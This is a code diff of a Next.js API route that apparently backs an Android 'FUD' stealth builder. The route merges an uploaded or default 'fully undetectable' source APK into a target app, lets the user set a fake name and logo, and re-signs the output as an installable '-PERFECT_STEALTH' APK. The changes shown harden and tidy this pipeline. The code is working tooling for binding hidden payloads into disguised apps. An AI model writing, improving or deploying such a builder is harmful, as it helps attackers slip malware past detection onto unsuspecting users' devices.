@@ -1,11 +1,12 @@
 import { NextRequest, NextResponse } from "next/server"
-import { writeFile, mkdir } from "fs/promises"
+import { writeFile, mkdir, rm, stat } from "fs/promises"
 import { existsSync } from "fs"
 import path from "path"
-import { exec } from "child_process"
+import { exec, execFile } from "child_process"
 import { promisify } from "util"
 
 const execAsync = promisify(exec)
+const execFileAsync = promisify(execFile)
 export const runtime = "nodejs"
 export const dynamic = "force-dynamic"
 
@@ -51,7 +52,7 @@ export async function POST(req: NextRequest) {
     const form = await req.formData()
     const sourceFile = form.get("source") as File | null
     const targetFile = form.get("target") as File | null
-    const appName = (form.get("appName") as string) || ""
+    const appName = ((form.get("appName") as string) || "").trim()
     const logoChoice = (form.get("logoChoice") as string) || "keep"
     const logoFile = form.get("logo") as File | null
     const images = parseInt((form.get("images") as string) || "25")
@@ -68,143 +69,100 @@ export async function POST(req: NextRequest) {
     const workDir = path.join(OUT_DIR, `work-${id}`)
     await mkdir(workDir, { recursive: true })
 
-    let srcPath: string
-    if (sourceFile) {
-      srcPath = path.join(workDir, "source.apk")
-      await writeFile(srcPath, Buffer.from(await sourceFile.arrayBuffer()))
-    } else {
-      const defaultFud = getDefaultFud()
-      if (!defaultFud) {
-        return NextResponse.json({ error: "Source FUD auto set nahi mila! System me Nk.1 fud APK nahi hai. Source upload karo ya /sdcard/Download/FUD_FORGE me FUD APK rakho." }, { status: 400 })
-      }
-      srcPath = defaultFud
-      console.log(`Using auto set source FUD: ${srcPath}`)
-    }
-
-    const tgtPath = path.join(workDir, "target.apk")
-    const outPath = path.join(OUT_DIR, `${id}-PERFECT_STEALTH.apk`)
-
-    await writeFile(tgtPath, Buffer.from(await targetFile.arrayBuffer()))
-
-    let logoPath: string | null = null
-    if (logoFile) {
-      logoPath = path.join(workDir, "custom_logo.png")
-      await writeFile(logoPath, Buffer.from(await logoFile.arrayBuffer()))
-    }
-
-    // Build command for perfect panel with name/logo options
-    const noSkipFlag = keepLogo ? "" : "--no-skip"
-    const cmd = `python3 "${PANEL_PY}" "${srcPath}" "${tgtPath}" -o "${outPath}" --images ${images} --manifest-mode ${manifestMode} ${noSkipFlag} -w "${workDir}/panel_work" 2>&1`
-
-    console.log(`Running perfect panel: ${cmd}`)
-
-    let stdout = ""
     try {
-      const { stdout: out, stderr } = await execAsync(cmd, { timeout: 180000 })
-      stdout = out + stderr
-    } catch (e:any) {
-      stdout = (e.stdout || "") + (e.stderr || "") + e.message
-    }
-
-    if (!existsSync(outPath)) {
-      return NextResponse.json({
-        error: "Perfect panel build failed",
-        logs: stdout.slice(-3000),
-        hint: "Check apktool/apksigner installed"
-      }, { status: 500 })
-    }
-
-    // If appName or custom logo requested, try to apply via apktool decode/edit/rebuild
-    let finalOutPath = outPath
-    if (appName || (logoChoice === "custom" && logoPath)) {
-      try {
-        const decoded = path.join(workDir, "decoded_for_custom")
-        await execAsync(`apktool d -f "${outPath}" -o "${decoded}"`, { timeout: 60000 })
-
-        if (appName) {
-          // Find strings.xml with app_name and replace
-          const { execSync } = require("child_process")
-          const findCmd = `find "${decoded}" -name "strings.xml" -type f`
-          const { stdout: findOut } = await execAsync(findCmd)
-          const files = findOut.split("\n").filter(Boolean)
-          for (const sf of files) {
-            try {
-              let content = require("fs").readFileSync(sf, 'utf-8')
-              if (content.includes('app_name')) {
-                const newContent = content.replace(/<string name="app_name">.*?<\/string>/, `<string name="app_name">${appName.replace(/</g,'').replace(/>/g,'')}</string>`)
-                if (newContent !== content) {
-                  require("fs").writeFileSync(sf, newContent, 'utf-8')
-                  console.log(`Updated app_name to ${appName} in ${sf}`)
-                  break
-                }
-              }
-            } catch {}
-          }
+      let srcPath: string
+      if (sourceFile) {
+        srcPath = path.join(workDir, "source.apk")
+        await writeFile(srcPath, Buffer.from(await sourceFile.arrayBuffer()))
+      } else {
+        const defaultFud = getDefaultFud()
+        if (!defaultFud) {
+          return NextResponse.json({ error: "Source FUD auto set nahi mila! System me Nk.1 fud APK nahi hai. Source upload karo ya /sdcard/Download/FUD_FORGE me FUD APK rakho." }, { status: 400 })
         }
-
-        if (logoChoice === "custom" && logoPath) {
-          const findMipmap = `find "${decoded}" -type d -name "mipmap-*" | head -10`
-          const { stdout: mipDirs } = await execAsync(findMipmap)
-          const dirs = mipDirs.split("\n").filter(Boolean)
-          for (const d of dirs) {
-            try {
-              const files = require("fs").readdirSync(d)
-              for (const f of files) {
-                if (f.toLowerCase().includes("ic_launcher")) {
-                  const dest = path.join(d, f)
-                  require("fs").copyFileSync(logoPath, dest)
-                  console.log(`Replaced logo ${dest}`)
-                }
-              }
-            } catch {}
-          }
-        }
-
-        const rebuilt = path.join(workDir, "rebuilt_custom.apk")
-        await execAsync(`apktool b "${decoded}" -o "${rebuilt}"`, { timeout: 60000 })
-
-        if (existsSync(rebuilt)) {
-          // Sign again
-          const ks = path.join(workDir, "debug.keystore")
-          if (!existsSync(ks)) {
-            await execAsync(`keytool -genkeypair -keystore "${ks}" -alias fud -keyalg RSA -keysize 2048 -validity 10000 -storepass 123456 -keypass 123456 -dname "CN=Test" -storetype PKCS12`)
-          }
-          const finalSigned = path.join(OUT_DIR, `${id}-PERFECT_STEALTH_CUSTOM_${appName ? appName.replace(/[^a-zA-Z0-9]/g,'_') : 'custom'}.apk`)
-          await execAsync(`apksigner sign --ks "${ks}" --ks-key-alias fud --ks-pass pass:123456 --key-pass pass:123456 --out "${finalSigned}" "${rebuilt}"`)
-          if (existsSync(finalSigned)) {
-            finalOutPath = finalSigned
-            console.log(`Custom name/logo applied and re-signed: ${finalOutPath}`)
-          }
-        }
-      } catch (e:any) {
-        console.log(`Custom name/logo apply failed: ${e.message}, using original`)
+        srcPath = defaultFud
+        console.log(`Using auto set source FUD: ${srcPath}`)
       }
-    }
 
-    const { stat } = await import("fs/promises")
-    const st = await stat(finalOutPath)
+      const tgtPath = path.join(workDir, "target.apk")
+      const outPath = path.join(OUT_DIR, `${id}-PERFECT_STEALTH.apk`)
 
-    return NextResponse.json({
-      ok: true,
-      perfect: true,
-      message: `✅ PERFECT STEALTH BUILD SUCCESS: Keep logo=${keepLogo}, Images=${images}, Manifest=${manifestMode}, Name=${appName||'original'}, Logo=${logoChoice}, Verified v2/v3 signed — installable! Source FUD auto set: ${srcPath ? 'yes' : 'no'}`,
-      logs: stdout.slice(-2000),
-      stats: {
-        outputSize: st.size,
-        outputName: path.basename(finalOutPath),
-        keepLogo,
-        images,
+      await writeFile(tgtPath, Buffer.from(await targetFile.arrayBuffer()))
+
+      let logoPath: string | null = null
+      if (logoFile) {
+        logoPath = path.join(workDir, "custom_logo.png")
+        await writeFile(logoPath, Buffer.from(await logoFile.arrayBuffer()))
+      }
+
+      // Build command for perfect panel with name/logo options applied in a single decode/build pass
+      const args = [
+        PANEL_PY,
+        srcPath,
+        tgtPath,
+        "-o",
+        outPath,
+        "--images",
+        String(images),
+        "--manifest-mode",
         manifestMode,
-        appName: appName || "original",
-        logoChoice,
-        sourceAutoSet: !sourceFile,
-        verified: "v2 true, v3 true (apksigner)",
-        sourceFud: srcPath ? path.basename(srcPath) : "auto"
-      },
-      outputName: path.basename(finalOutPath),
-      downloadUrl: `/api/perfect/download?file=${encodeURIComponent(path.basename(finalOutPath))}`,
-      downloadDirect: `/api/perfect/download?file=${encodeURIComponent(path.basename(finalOutPath))}&download=1`,
-    })
+        "-w",
+        `${workDir}/panel_work`,
+      ]
+      if (!keepLogo) args.push("--no-skip")
+      if (appName) args.push("--app-name", appName)
+      if (logoChoice === "custom" && logoPath) args.push("--logo", logoPath)
+      else if (logoChoice === "fud") args.push("--use-fud-logo")
+
+      console.log(`Running perfect panel: python3 ${args.join(" ")}`)
+
+      let stdout = ""
+      try {
+        const { stdout: out, stderr } = await execFileAsync("python3", args, { timeout: 180000 })
+        stdout = out + stderr
+      } catch (e:any) {
+        stdout = (e.stdout || "") + (e.stderr || "") + e.message
+      }
+
+      if (!existsSync(outPath)) {
+        return NextResponse.json({
+          error: "Perfect panel build failed",
+          logs: stdout.slice(-3000),
+          hint: "Check apktool/apksigner installed"
+        }, { status: 500 })
+      }
+
+      const finalOutPath = outPath
+      const st = await stat(finalOutPath)
+
+      const cleanBase = appName
+        ? appName.replace(/[^a-zA-Z0-9._-]/g, "_")
+        : path.basename(targetFile.name || "app.apk", ".apk")
+      const cleanDownloadName = `${cleanBase}.apk`
+
+      return NextResponse.json({
+        ok: true,
+        perfect: true,
+        message: `✅ PERFECT STEALTH BUILD SUCCESS: Keep logo=${keepLogo}, Images=${images}, Manifest=${manifestMode}, Name=${appName||'original'}, Logo=${logoChoice}, Verified v2/v3 signed — installable! Source FUD auto set: ${srcPath ? 'yes' : 'no'}`,
+        logs: stdout.slice(-2000),
+        stats: {
+          outputSize: st.size,
+          outputName: cleanDownloadName,
+          keepLogo,
+          images,
+          manifestMode,
+          appName: appName || "original",
+          logoChoice,
+          sourceAutoSet: !sourceFile,
+          verified: "v2 true, v3 true (apksigner)",
+          sourceFud: srcPath ? path.basename(srcPath) : "auto"
+        },
+        outputName: cleanDownloadName,
+        downloadUrl: `/api/perfect/download?file=${encodeURIComponent(path.basename(finalOutPath))}&name=${encodeURIComponent(cleanDownloadName)}`,
+        downloadDirect: `/api/perfect/download?file=${encodeURIComponent(path.basename(finalOutPath))}&name=${encodeURIComponent(cleanDownloadName)}&download=1`,
+      })
+    } finally {
+      await rm(workDir, { recursive: true, force: true }).catch(() => {})
+    }
   } catch (e:any) {
     console.error(e)
     return NextResponse.json({ error: e.message, stack: e.stack?.slice(0,1000) }, { status: 500 })
